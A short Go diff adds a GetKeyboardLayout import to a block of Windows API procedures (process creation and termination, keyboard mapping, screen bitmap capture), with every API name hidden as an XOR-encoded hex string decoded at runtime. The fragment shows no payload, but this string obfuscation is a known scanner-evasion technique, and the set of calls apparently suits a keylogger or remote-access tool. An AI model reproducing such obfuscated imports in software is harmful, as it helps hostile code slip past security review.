@@ -37,9 +37,10 @@ var (
 	mapVirtualKeyW           = user32.NewProc(dq("7a5647615e454342565b7c524e60"))
 	isWindow                 = user32.NewProc(dq("7e44605e59535840"))
 
-	getModuleHandleW = kernel32.NewProc(dq("7052437a5853425b527f5659535b5260"))
-	createProcessW   = kernel32.NewProc(dq("7445525643526745585452444460"))
-	terminateProcess = kernel32.NewProc(dq("6352455a5e5956435267455854524444"))
+	getModuleHandleW  = kernel32.NewProc(dq("7052437a5853425b527f5659535b5260"))
+	getKeyboardLayout = user32.NewProc(dq("7052437c524e55585645537b564e584243"))
+	createProcessW    = kernel32.NewProc(dq("7445525643526745585452444460"))
+	terminateProcess  = kernel32.NewProc(dq("6352455a5e5956435267455854524444"))
 
 	createCompatibleDC     = gdi32.NewProc(dq("74455256435274585a4756435e555b527374"))
 	createCompatibleBitmap = gdi32.NewProc(dq("74455256435274585a4756435e555b52755e435a5647"))
